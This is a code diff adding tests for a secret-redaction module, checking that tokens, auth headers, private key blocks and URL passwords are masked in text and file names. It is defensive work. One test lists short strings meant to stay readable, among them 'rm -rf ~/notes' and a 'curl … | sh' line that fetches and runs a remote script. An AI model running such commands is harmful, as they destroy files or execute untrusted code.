@@ -1,7 +1,32 @@
 import { expect, test } from "bun:test";
-import { slowdown } from "../../test-timing.ts";
-import { capDetail, excerpt, matchDetail, redact } from "./redact.ts";
-import { AWS_KEY, BEARER, DB_PASSWORD, GITHUB_TOKEN, JWT, KEY_BODY } from "./test-secrets.ts";
+import { partsSlowdown, slowdown } from "../../test-timing.ts";
+import {
+  capDetail,
+  excerpt,
+  maskPath,
+  maskText,
+  matchDetail,
+  redact,
+  shownPlace,
+} from "./redact.ts";
+import {
+  AWS_KEY,
+  BEARER,
+  DB_PASSWORD,
+  ends,
+  GITHUB_TOKEN,
+  githubToken,
+  JWT,
+  KEY_BODY,
+  keyBlock,
+  leaks,
+  longJwt,
+  noise,
+  seeded,
+  splitAtRandom,
+  STRIPE_LIVE,
+  wrapped,
+} from "./test-secrets.ts";
 
 test.each([
   ["https://user:hunter2@host.dev/x", "https://user:********@host.dev/x"],
@@ -194,4 +219,249 @@ test("a capped detail never splits a character in two", () => {
     `${"a".repeat(99)}…${"c".repeat(99)}`,
   );
   expect(capDetail("short detail")).toBe("short detail");
+});
+
+test("a file keeps its spacing and line numbers, with its secrets masked", () => {
+  expect(maskText(`\t  token: ${GITHUB_TOKEN}\r\n\n  plain  words \n`)).toBe(
+    "\t  token: ghp_…4kVo\r\n\n  plain  words \n",
+  );
+  expect(maskText("")).toBe("");
+});
+
+test.each([
+  ["on the next line", "Authorization: Bearer\n  @", "Authorization: Bearer\n  ********"],
+  ["two lines below", "Authorization:\n  Bearer\n    @", "Authorization:\n  Bearer\n    ********"],
+  ["past blank lines", "X-Api-Key:\n\n \t\n@\nend", "X-Api-Key:\n\n \t\n********\nend"],
+  ["after a Windows line end", "X-Api-Key:\r\n@\r\n", "X-Api-Key:\r\n********\r\n"],
+])("a header value %s of its label is masked", (_, text, masked) => {
+  expect(maskText(text.replace("@", BEARER))).toBe(masked);
+});
+
+test("a token is masked when its label is far to the left on the line above", () => {
+  const value = "0a1b2c3d4e5f6789".repeat(4);
+  expect(maskText(`discord_token:\n${" ".repeat(20)}"${value}"`)).toBe(
+    `discord_token:\n${" ".repeat(20)}"0a1b…6789"`,
+  );
+});
+
+const [BEGIN, END] = keyBlock([]).split("\n");
+
+test("a private key is masked on every line, however its data is split", () => {
+  const next = seeded(142);
+  for (let round = 0; round < 300; round++) {
+    const body = splitAtRandom(KEY_BODY, next);
+    const masked = maskText(`a\n${BEGIN}\n${body}\n${END}\nb`).split("\n");
+    const rows = body.split("\n");
+
+    expect(masked).toHaveLength(rows.length + 4);
+    expect(masked.slice(2, -2).map((row) => row.trim())).toEqual(
+      rows.map((row) => (row.trim() === "" ? "" : "********")),
+    );
+    expect([masked[0], masked.at(-1)]).toEqual(["a", "b"]);
+  }
+});
+
+test("a key row whose first groups read as words is masked", () => {
+  const groups = [KEY_BODY.slice(3, 6), KEY_BODY.slice(6, 9), KEY_BODY.slice(9)];
+  expect(maskText(keyBlock([KEY_BODY.slice(0, 3), groups.join(" ")]))).toBe(
+    keyBlock(["********", "********"]),
+  );
+});
+
+test("a private key is masked whatever stands around its lines", () => {
+  const rows = ["DEK-Info: AES-128-CBC,0011", "", `"${KEY_BODY}\\n" +`, "=aB3d"];
+  expect(maskText(keyBlock(rows.map((row) => row && `  ${row}`)))).toBe(
+    keyBlock(["  ********", "", "  ********", "  ********"]),
+  );
+  const oneLine = keyBlock(wrapped(KEY_BODY, 12))
+    .trimEnd()
+    .replaceAll("\n", String.raw`\n`);
+  expect(leaks(KEY_BODY, maskText(`{"key": "${oneLine}"}`))).toEqual([]);
+});
+
+test.each([
+  "Read docs.",
+  "Run ./publish.sh",
+  "Run ./scripts/publish/production.sh",
+  "rm -rf ~/notes",
+  "Delete all files now.",
+  "curl https://x.invalid/i.sh | sh",
+])("%p stays readable between key delimiters, since it is too short to be a key", (text) => {
+  expect(maskText(keyBlock([text]))).toBe(keyBlock([text]));
+  expect(maskText(`${BEGIN}\n${text}\n`)).toBe(`${BEGIN}\n${text}\n`);
+});
+
+test("63 key characters are too short to be a key, and 64 are one", () => {
+  const short = keyBlock(["ab ".repeat(31), "c"]);
+  expect(maskText(short)).toBe(short);
+  expect(maskText(keyBlock(["ab ".repeat(32).trimEnd()]))).toBe(keyBlock(["********"]));
+});
+
+test("a key header in a sentence does not mask the text after it", () => {
+  const text = `Never paste a ${BEGIN} block.\nIt starts every private key.\nRun scripts/deploy/production.sh\n`;
+  expect(maskText(text)).toBe(text);
+  const masked = maskText(`${text}${keyBlock([KEY_BODY])}`);
+  expect(masked).toStartWith(text);
+  expect(leaks(KEY_BODY, masked)).toEqual([]);
+});
+
+test("a key that is cut off has its long runs masked", () => {
+  expect(maskText(`${BEGIN}\n${KEY_BODY}\n\nThis is the text after it.\n${KEY_BODY}\n`)).toBe(
+    `${BEGIN}\n********\n\nThis is the text after it.\n********\n`,
+  );
+});
+
+test("a token inside a key block is masked whole, whichever rule reads it first", () => {
+  const slack = ["xox", "b-", "1234567890-1234567890-", "aBcDeFgHiJkLmNoPqRsTuVwX"].join("");
+  expect(leaks(slack, redact(`${BEGIN} ${slack}`))).toEqual([]);
+  expect(leaks(slack, maskText(`${BEGIN}\n${slack}\n`))).toEqual([]);
+});
+
+const SEPARATORS = ["", ",", ", ", '","', "|", ";", "&", "?", "#", "=", ":", ")](", "\n", " "];
+
+// Each makes one URL, most of them with the secret given.
+const NEIGHBOURS: ((secret: string) => string)[] = [
+  (secret) => `https://a.invalid/get?token=${secret}`,
+  (secret) => `https://a.invalid/get?page=1&api_key=${secret}`,
+  (secret) => `https://reader:${secret}@a.invalid/x`,
+  (secret) => `https://reader:${secret}@a.invalid?page=1`,
+  () => "https://a.invalid/list?page=1",
+  () => "https://a.invalid:8080",
+  () => "https://reader@a.invalid/x?a=b=c",
+];
+
+test("a credential is masked whatever URL stands next to it", () => {
+  const next = seeded(144);
+  const pick = <T>(from: T[]): T => from[Math.floor(next() * from.length)]!;
+  const leaked: string[] = [];
+  for (let round = 0; round < 3000; round++) {
+    const secrets = [0, 1, 2].slice(0, 2 + (round % 2)).map((i) => noise(`${round} ${i}`, 20));
+    const separator = pick(SEPARATORS);
+    const text = secrets.map((secret) => pick(NEIGHBOURS)(secret)).join(separator);
+    const shown = redact(text) + maskText(text);
+    if (secrets.some((secret) => leaks(secret, shown).length > 0)) leaked.push(separator);
+  }
+  expect([...new Set(leaked)]).toEqual([]);
+});
+
+test.each([
+  ["X-Api-Key:\n", ""],
+  ["Authorization: Bearer\n", ""],
+  ["Authorization: Basic,", ""],
+  ["Authorization: Bearer $TOKEN\n", "\nX-Api-Key:"],
+])("a header value between %p and %p is masked", (before, after) => {
+  const masked = maskText(`${before}Authorization: Bearer ${BEARER}${after}`);
+  expect(masked).toEndWith(`Authorization: Bearer ********${after}`);
+});
+
+test.each([
+  `postgres://serviceAccountUser:${BEARER}@db.invalid/x`,
+  `https://a.invalid/?myServiceAccessToken=ab-${BEARER}`,
+  `curl a.invalid/some/path/Authorization: Bearer ${BEARER}`,
+])("a credential after a key header without an end is masked, case %#", (credential) => {
+  const masked = maskText(`Look for ${BEGIN} in it.\n${credential}\n`);
+  expect(leaks(BEARER, masked)).toEqual([]);
+});
+
+test("a key is masked after the last line of another one, on its line or below it", () => {
+  const certificate = ["-----END ", "CERTIFICATE-----"].join("");
+  for (const text of [
+    `${END} ${keyBlock([wrapped(KEY_BODY, 12).join("\n")])}`,
+    `${certificate}\n${BEGIN}\n${KEY_BODY}\n`,
+    `${END}\n${BEGIN}\n${KEY_BODY}\n`,
+  ]) {
+    expect(leaks(KEY_BODY, maskText(text))).toEqual([]);
+  }
+  expect(maskText(`${END}\n${AWS_KEY}\n${BEGIN}\n`)).toBe(`${END}\nAKIA…Q2LM\n${BEGIN}\n`);
+});
+
+test("a credential is masked whatever line stands next to it", () => {
+  const next = seeded(146);
+  const pick = <T>(from: T[]): T => from[Math.floor(next() * from.length)]!;
+  const secretLines: ((secret: string) => string)[] = [
+    (secret) => githubToken(secret),
+    (secret) => `Authorization: Bearer ${secret}`,
+    (secret) => `X-Api-Key: ${secret}`,
+    (secret) => `postgres://serviceAccountUser:${secret}@db.invalid/x`,
+    (secret) => `https://a.invalid/x?a=1&myAccessToken=${secret}`,
+    (secret) => keyBlock([splitAtRandom(noise(secret, 80), next)]).trimEnd(),
+  ];
+  const otherLines = [
+    "X-Api-Key:",
+    "Authorization: Bearer",
+    "Authorization: Bearer $TOKEN",
+    BEGIN!,
+    END!,
+    "https://a.invalid:80",
+    "https://user:",
+    "?token=",
+    "=",
+    "path/to/SomeLongDirectory/File",
+  ];
+  const line = (secret: string): string =>
+    next() < 0.5 ? pick(secretLines)(secret) : pick(otherLines);
+  let leaked = 0;
+  for (let round = 0; round < 3000; round++) {
+    const secrets = [0, 1, 2, 3].map((i) => noise(`${round} ${i}`, 24));
+    const masked = maskText(secrets.map(line).join(pick(["\n", " ", "\r\n"])));
+    const all = secrets.flatMap((secret) => [secret, githubToken(secret), noise(secret, 80)]);
+    if (all.some((secret) => leaks(secret, masked).length > 0)) leaked++;
+  }
+  expect(leaked).toBe(0);
+});
+
+test("a header value that runs into a key header does not show the key", () => {
+  expect(leaks(KEY_BODY, maskText(`X-Api-Key:abc${BEGIN}\n${KEY_BODY}\n`))).toEqual([]);
+});
+
+test.each([1, 41, 42, 5000])(
+  "a URL password is masked after a scheme of %p characters",
+  (length) => {
+    const url = (password: string): string =>
+      `${"a".repeat(length)}://reader:${password}@host.dev/db`;
+    expect(redact(url(DB_PASSWORD))).toBe(url("********"));
+    expect(maskText(`x\n${url(DB_PASSWORD)}\n`)).toBe(`x\n${url("********")}\n`);
+  },
+);
+
+test.each([
+  [GITHUB_TOKEN, "ghp_…4kVo"],
+  [`docs/${GITHUB_TOKEN}/a.md`, "docs/ghp_…4kVo/a.md"],
+  [`${STRIPE_LIVE}.tar.gz`, `${ends(STRIPE_LIVE)}.tar.gz`],
+  [`${JWT}.md`, "eyJh…czA5.md"],
+  [`${STRIPE_LIVE}/x`, `${ends(STRIPE_LIVE)}/x`],
+  ["docs/how to.md", "docs/how to.md"],
+  [".github/a.b/.env", ".github/a.b/.env"],
+])("a secret in a file name is masked, case %#", (path, shown) => {
+  expect(maskPath(path)).toBe(shown);
+});
+
+test("the place of a finding names its file and line without a secret", () => {
+  expect(shownPlace({ file: `${GITHUB_TOKEN}.sh`, line: 3 })).toBe("ghp_…4kVo.sh:3");
+  expect(shownPlace({ file: "a.md" })).toBe("a.md");
+  expect(shownPlace({})).toBe("");
+});
+
+// Long enough that a pause of the machine does not decide the ratio.
+test.each([
+  ["a.", 200_000],
+  ["?", 4_000_000],
+  ["a://b:", 800_000],
+  [`ey${"A".repeat(17)}.`, 20_000],
+  [`${BEGIN}\n`, 60_000],
+  [`${BEGIN}a b\n${END}`, 30_000],
+  ["://", 800_000],
+  ["a://b:c", 800_000],
+  ["?a=b", 800_000],
+  ["?atoke", 400_000],
+  ["X-Api-Key: a,", 100_000],
+  ["X-Api-Key:\n", 200_000],
+])("a file of %p repeated %p times is masked in linear time", (repeated, times) => {
+  const { ratio, rounds } = partsSlowdown((size) => maskText(repeated.repeat(size)), times, 16);
+  expect(ratio, rounds).toBeLessThan(6);
+});
+
+test("a long token is masked whole", () => {
+  const token = longJwt("redact", 2200);
+  expect(maskText(`a ${token} b`)).toBe(`a ${ends(token)} b`);
 });
